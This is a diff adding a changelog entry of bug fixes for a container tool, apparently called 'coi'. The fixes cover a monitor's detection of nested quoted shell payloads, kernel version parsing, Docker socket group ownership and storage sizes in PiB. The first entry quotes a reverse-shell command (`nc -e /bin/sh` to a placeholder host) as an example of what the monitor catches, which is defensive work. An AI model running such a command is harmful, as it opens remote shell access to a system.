@@ -8,6 +8,7 @@
 
 ### Bug Fixes
 
+- [Bug Fix] **A reverse shell in a quoted nested shell payload is detected** — the monitor read the payload of a shell run inside another shell's `-c` code (`bash -c "sh -c 'nc -e /bin/sh host 4444'"`) with its quotes, so it missed a quoted `nc -e` and read a benign `ruby -E UTF-8 s.rb tcp` as a `ruby -e` one-liner. It now removes the payload's quotes as the shell does.
 - [Bug Fix] **The kernel version check reads Debian and Raspberry Pi OS kernels** — a release with a `+` suffix (`6.12.38+deb13-amd64`, `6.12.25+rpt-rpi-v8`) failed to parse, so `coi health` reported "Could not parse kernel version" and the startup check for kernels older than 5.15 was skipped.
 - [Bug Fix] **The image's Docker socket group follows `CODE_USER` (#1271)** — `build.sh` wrote `"group": "code"` to `/etc/docker/daemon.json` and `SocketGroup=code` to the `docker.socket` drop-in, so a build script that changes `CODE_USER` left the socket owned by a group the user is not in.
 - [Bug Fix] **`coi health` reads storage pool sizes given in PiB** — `incus storage info` prints a pool of 1 PiB or more as e.g. `1.50PiB`, which the check took as 1.5 GiB, so the pool's usage and free space were wrong.
